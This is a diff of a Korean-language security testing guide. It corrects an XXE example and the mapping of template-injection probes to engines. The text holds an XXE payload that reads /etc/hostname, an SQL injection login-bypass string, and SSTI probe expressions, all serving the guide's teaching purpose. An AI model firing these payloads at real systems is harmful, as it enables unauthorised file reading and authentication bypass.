@@ -58,8 +58,8 @@ flowchart TD
 
 ### 확인 방법 (파일 읽기 및 Blind OOB)
 ```xml
-<!-- 1. 기본 파일 읽기 확인 -->
 <?xml version="1.0"?>
+<!-- 1. 기본 파일 읽기 확인 -->
 <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/hostname"> ]>
 <user><name>&xxe;</name></user>
 
@@ -206,9 +206,9 @@ SELECT * FROM users WHERE id = '' OR '1'='1' --' AND pw = '...'
 
 ```text
 {{7*7}}    → 응답에 49가 찍히면 Jinja2 / Twig 등 템플릿 엔진이 코드로 해석 중!
-${7*7}     → FreeMarker / Velocity / Spring EL 계열 확인
+${7*7}     → FreeMarker / Spring EL 계열 확인
 <%= 7*7 %> → ERB / JSP 계열 확인
-#{7*7}     → Thymeleaf / Ruby 계열 확인
+#{7*7}     → Pug / Ruby 문자열 보간 계열 확인
 ```
 
 엔진 종류에 따라 후속 반응이 달라지므로(예: `{{7*'7'}}`이 `49`면 Twig, `7777777`이면 Jinja2), 결과 차이로 템플릿 엔진을 특정합니다.
